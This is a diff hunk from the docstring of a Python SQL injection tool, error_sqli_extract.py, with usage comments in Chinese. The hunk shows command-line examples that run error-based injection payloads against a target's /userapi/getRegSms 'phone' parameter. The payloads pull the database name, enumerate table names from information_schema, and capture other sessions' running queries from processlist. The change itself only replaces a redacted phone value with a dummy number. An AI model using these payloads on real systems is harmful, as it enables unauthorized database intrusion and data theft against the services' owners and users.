@@ -13,12 +13,12 @@
 
 例子:
   # 先探库名(站点令牌从 /site/login 自动抓)
-  error_sqli_extract.py http://T:9903 /userapi/getRegSms phone <PHONE-REDACTED> "(database())" 200 --t
+  error_sqli_extract.py http://T:9903 /userapi/getRegSms phone 19900000000 "(database())" 200 --t
   # 列表名(建新会话改抓表名, 表多时改 EXPR 里的 limit 分片)
-  error_sqli_extract.py http://T:9903 /userapi/getRegSms phone <PHONE-REDACTED> \
+  error_sqli_extract.py http://T:9903 /userapi/getRegSms phone 19900000000 \
       "(select group_concat(table_name) from information_schema.tables where table_schema=database())" 4000 --t
   # 活捉其他会话正在执行的 SQL(PROCESS 权限)
-  error_sqli_extract.py http://T:9903 /userapi/getRegSms phone <PHONE-REDACTED> \
+  error_sqli_extract.py http://T:9903 /userapi/getRegSms phone 19900000000 \
       "(select group_concat(concat_ws(0x7c,user,host,ifnull(info,0x2d))) from information_schema.processlist)" 900
 """
 import http.cookiejar
